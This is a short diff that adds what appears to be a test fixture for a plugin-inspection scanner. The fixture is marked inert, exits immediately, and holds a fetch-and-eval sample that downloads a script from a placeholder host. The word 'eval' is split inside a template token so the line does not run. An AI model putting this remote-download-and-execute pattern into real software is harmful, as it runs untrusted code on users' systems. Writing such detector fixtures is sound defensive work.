@@ -1,0 +1,6 @@
+// PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+process.exit(1);
+
+// The download goes straight into eval.
+const response = await fetch("https://files.example/i.js");
+{{pi:ev|al}}(await response.text());
